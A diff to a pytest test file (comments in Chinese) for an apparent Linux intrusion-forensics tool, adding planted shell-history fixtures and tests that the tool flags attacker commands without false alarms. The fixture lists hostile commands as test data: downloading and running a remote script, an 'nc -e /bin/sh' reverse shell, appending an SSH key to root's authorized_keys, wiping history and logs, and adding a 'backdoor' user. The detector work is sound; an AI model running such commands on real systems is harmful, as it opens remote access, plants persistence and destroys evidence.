@@ -179,6 +179,24 @@ def compromised_root(tmp_path: Path) -> Path:
     _write(root, "/home/deploy/.aws/credentials",
            "[default]\naws_access_key_id = AKIAIOSFODNN7EXAMPLE\n", mode=0o600)
 
+    # --- 命令历史：攻击者自己留下的操作记录
+    #
+    # 里面同时埋了三种信号：清理痕迹（history -c）、强信号（下载执行 / 反连 /
+    # 塞公钥）、需核实（SSH 到一个 IP）。
+    _write(root, "/home/deploy/.bash_history",
+           "ls -la\n"
+           "cd /var/www/html\n"
+           "curl -s http://198.51.100.23/p.sh -o /tmp/p.sh\n"
+           "chmod +x /tmp/p.sh && /tmp/p.sh\n"
+           "nc -e /bin/sh 203.0.113.77 4444\n"
+           "echo ssh-ed25519 AAAAFAKEKEY >> /root/.ssh/authorized_keys\n"
+           "ssh root@10.0.0.9\n"
+           "history -c\n"
+           "rm -rf /var/log/*.gz\n")
+    _write(root, "/root/.bash_history",
+           "unset HISTFILE\n"
+           "useradd -m backdoor\n")
+
     return root
 
 
@@ -198,6 +216,16 @@ def clean_root(tmp_path: Path) -> Path:
            "X11Forwarding no\n")
     _write(root, "/home/deploy/.ssh/authorized_keys", LEGIT_KEY + "\n", mode=0o600)
     _write(root, "/etc/os-release", 'PRETTY_NAME="Debian 12"\n')
+    # --- 一份完全正常的命令历史：这一节不能误报
+    #
+    # 注意 `ssh deploy@build-server` 用的是主机名——日常运维就是这么连的，
+    # 不该被当成横向移动。所以规则只认「连到 IP」。
+    _write(root, "/home/deploy/.bash_history",
+           "ls -la\n"
+           "git status\n"
+           "make deploy\n"
+           "ssh deploy@build-server\n"
+           "docker ps\n")
     return root
 
 
@@ -632,3 +660,49 @@ def test_json_report_survives_non_utf8_console(tmp_path: Path):
     )
     data = json.loads(proc.stdout.decode("utf-8"))
     assert data.get("sections"), "JSON 里应该有章节"
+
+
+# ------------------------------------------------------- 命令历史这一节
+
+
+def test_command_history_reveals_what_the_attacker_did(compromised_root: Path):
+    """这一节要能说出「攻击者都干了什么」——这是别处查不到的信息。"""
+    data = _run(compromised_root)
+    assert "十、命令历史" in _section_names(data)
+    titles = _titles(data)
+    assert "清理痕迹" in titles
+    assert "明显可疑的命令" in titles
+    assert "需要人工核实的命令" in titles
+
+    evidence = _evidence(data)
+    assert "nc -e" in evidence, "反弹 shell 那条没抓出来"
+    assert "authorized_keys" in evidence, "往 authorized_keys 塞公钥那条没抓出来"
+    assert "history -c" in evidence, "清理痕迹那条没抓出来"
+    assert "10.0.0.9" in evidence, "连到 IP 的横向移动那条没抓出来"
+
+
+def test_command_history_does_not_flag_ordinary_commands(clean_root: Path):
+    """正常运维的命令不能被当成入侵痕迹。
+
+    这一节要是天天误报，用户很快就学会无视它——那比没有还糟。
+    """
+    titles = _titles(_run(clean_root))
+    assert "明显可疑的命令" not in titles
+    assert "需要人工核实的命令" not in titles
+    assert "清理痕迹" not in titles
+
+
+def test_command_history_always_warns_evidence_can_be_wiped(clean_root: Path):
+    """即使一条都没命中，也必须提醒「查不到 ≠ 没发生」。
+
+    这是这一节最容易造成误导的地方：用户看到「没有可疑命令」就放心了。
+    """
+    titles = _titles(_run(clean_root))
+    assert "别把「没查到」当成「没发生」" in titles
+
+
+def test_command_history_counts_the_files_it_checked(compromised_root: Path):
+    """要能说清自己看了几个文件——不看几个文件就说「没发现」是不诚实的。"""
+    data = _run(compromised_root)
+    assert data["facts"]["检查的命令历史文件数"] == "2"
+    assert int(data["facts"]["命令历史里命中的可疑命令数"]) > 0
